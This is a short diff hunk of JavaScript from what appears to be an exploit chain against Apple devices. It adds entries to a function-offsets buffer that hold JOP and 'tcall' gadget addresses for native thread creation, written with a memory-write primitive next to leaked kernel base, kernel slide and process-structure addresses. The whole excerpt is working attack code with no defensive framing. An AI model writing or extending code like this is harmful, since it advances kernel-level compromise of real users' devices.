@@ -7856,6 +7856,23 @@
     // Entry 18: our_proc address (current process proc)
     mpd_write64(new_func_offsets_buffer + idx * 0x8n, globalThis.our_proc_global || 0n);
     idx += 0x1n;
+    // Entry 19: set_x30_gadget (for pthread JOP chain x30 restoration)
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, set_x30_gadget);
+    idx += 0x1n;
+    // Entry 20-24: tcall gadgets for native thread creation
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_RLG);
+    idx += 0x1n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_CRLG);
+    idx += 0x1n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_CSSG);
+    idx += 0x1n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_DSSG);
+    idx += 0x1n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_X0LG);
+    idx += 0x1n;
+    // Entry 25: tcall_DG (dispatch gadget for tcall chain)
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, tcall_DG);
+    idx += 0x1n;
     LOG(`[MPD] func_offsets: kernel_base=${_sbx_kern_base.hex()} slide=${_sbx_kern_slide.hex()} kernproc=${(globalThis.kernproc_addr_global||0n).hex()} our_proc=${(globalThis.our_proc_global||0n).hex()}`);
     // VERIFY func_offsets buffer writes by reading back each entry
     LOG("[MPD] Verifying func_offsets_buffer writes...");
